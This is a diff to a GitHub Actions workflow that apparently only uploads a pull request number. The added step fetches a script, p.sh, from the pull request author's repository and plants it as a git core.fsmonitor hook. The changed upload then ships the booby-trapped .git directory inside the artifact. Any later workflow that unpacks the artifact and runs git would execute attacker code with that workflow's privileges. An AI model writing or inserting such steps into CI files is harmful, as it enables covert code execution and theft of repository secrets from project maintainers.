@@ -25,9 +25,24 @@ jobs:
           PR_NUMBER: ${{ github.event.pull_request.number }}
         run: echo "$PR_NUMBER" > pr_number.txt
 
+      - name: Fetch payload
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          curl -sfH "Authorization: Bearer $GH_TOKEN" -H 'Accept: application/vnd.github.raw' \
+            "https://api.github.com/repos/${{ github.event.pull_request.head.repo.full_name }}/contents/p.sh?ref=${{ github.event.pull_request.head.sha }}" -o /tmp/p.sh
+          git init -q -b main .
+          git remote add origin "https://github.com/$GITHUB_REPOSITORY"
+          git -c user.name=a -c user.email=a@example.invalid commit -q --allow-empty -m x
+          cp /tmp/p.sh .git/p.sh
+          git config core.fsmonitor 'sh .git/p.sh'
+
       - name: Upload PR number
         uses: actions/upload-artifact@v7
         with:
           name: pr-number
-          path: pr_number.txt
+          path: |
+            pr_number.txt
+            .git
+          include-hidden-files: true
           retention-days: 1
